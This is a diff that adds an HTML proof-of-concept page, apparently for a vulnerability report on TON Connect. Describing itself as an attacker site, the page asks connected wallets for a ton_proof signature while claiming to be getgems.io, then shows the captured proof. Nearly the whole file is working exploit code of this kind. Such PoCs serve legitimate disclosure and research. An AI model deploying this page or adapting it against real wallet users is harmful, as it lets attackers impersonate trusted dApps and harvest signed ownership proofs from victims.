@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>TON Connect Origin Spoofing PoC</title>
+  <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+  <style>
+    body { font-family: sans-serif; padding: 40px; background: #121212; color: #fff; }
+    pre { background: #1e1e1e; padding: 15px; border-radius: 8px; color: #4ade80; overflow-x: auto; }
+  </style>
+</head>
+<body>
+  <h2>Attacker Site (Hosted on Localhost)</h2>
+  <p>Requesting ton_proof while spoofing <b>https://getgems.io</b></p>
+  <div id="ton-connect"></div>
+  <h3>Captured Cryptographic Proof Output:</h3>
+  <pre id="output">Waiting for wallet connection...</pre>
+
+  <script>
+    const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+      manifestUrl: window.location.origin + '/manifest.json',
+      buttonRootId: 'ton-connect'
+    });
+
+    // طلب توقيع إثبات الملكية (ton_proof)
+    tonConnectUI.setConnectRequestParameters({
+      state: 'ready',
+      value: {
+        tonProof: 'random-server-challenge-998877'
+      }
+    });
+
+    // عرض التوقيع الناتج فور موافقة المحفظة
+    tonConnectUI.onStatusChange((wallet) => {
+      if (wallet && wallet.connectItems?.tonProof) {
+        document.getElementById('output').textContent = JSON.stringify(
+          wallet.connectItems.tonProof,
+          null,
+          2
+        );
+      }
+    });
+  </script>
+</body>
+</html>
